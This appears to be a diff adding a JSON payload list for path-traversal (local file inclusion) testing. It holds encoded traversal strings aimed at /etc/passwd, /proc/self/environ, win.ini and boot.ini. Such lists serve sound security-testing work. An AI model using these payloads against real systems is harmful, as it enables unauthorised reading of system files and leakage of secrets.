@@ -1,0 +1,24 @@
+{
+  "name": "Path traversal",
+  "category": "lfi",
+  "purpose": "Reach files outside the intended directory through a path or filename parameter.",
+  "values": [
+    "../",
+    "../../",
+    "../../../",
+    "../../../../../../etc/passwd",
+    "..%2f..%2f..%2fetc%2fpasswd",
+    "..%252f..%252f..%252fetc%252fpasswd",
+    "....//....//....//etc/passwd",
+    "..\\..\\..\\windows\\win.ini",
+    "..%5c..%5c..%5cwindows%5cwin.ini",
+    "/etc/passwd",
+    "file:///etc/passwd",
+    "/proc/self/environ",
+    "C:\\boot.ini",
+    "%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    "..%c0%af..%c0%afetc%c0%afpasswd",
+    "/var/www/../../etc/passwd",
+    "....\\\\....\\\\windows\\win.ini"
+  ]
+}
